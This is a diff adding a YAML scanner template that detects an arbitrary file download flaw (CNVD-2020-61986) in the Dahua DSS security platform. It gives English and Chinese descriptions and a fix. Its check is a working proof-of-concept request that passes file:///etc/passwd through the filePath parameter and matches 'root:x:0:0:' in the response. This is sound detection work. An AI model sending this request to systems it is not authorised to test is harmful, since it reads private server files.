@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-dahua-dss-attach-download
+CVEId: "CNVD-2020-61986"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /itc/attachment_downloadByUrlAtt.action?filePath=file:///etc/passwd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '附件下载接口 filePath 支持 file:// 协议读取任意文件'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: "root:x:0:0:"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: 'DSS'
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华 DSS 任意文件下载（attachment_downloadByUrlAtt）
+    Description: |
+      大华 DSS 综合安防管理平台 /itc/attachment_downloadByUrlAtt.action 接口的 filePath 参数接受 file:// 协议且未校验路径，可读取服务器任意文件（CNVD-2020-61986）。
+      判定依据：读取 /etc/passwd 且响应体包含 root:x:0:0: 口令行，非仅凭 200。
+      已知边界：类 Unix 部署验证；Windows 部署需改用 c:/windows/win.ini 探测，本模板不覆盖。
+    Solution: |
+      升级官方补丁；禁止 filePath 使用 file:// 等协议并做路径白名单校验。
+    AffectedProducts: 浙江大华 DSS 系统
+  en:
+    Name: Dahua DSS Arbitrary File Download (attachment_downloadByUrlAtt)
+    Description: |
+      The filePath parameter of /itc/attachment_downloadByUrlAtt.action on Dahua DSS accepts the file:// scheme without validation, reading arbitrary server files (CNVD-2020-61986).
+      Detection: /etc/passwd content containing root:x:0:0:, not status-code-only.
+      Limits: Unix-like deployments; Windows needs a different probe not covered here.
+    Solution: |
+      Apply vendor patch; reject file:// in filePath and whitelist paths.
+    AffectedProducts: Dahua DSS
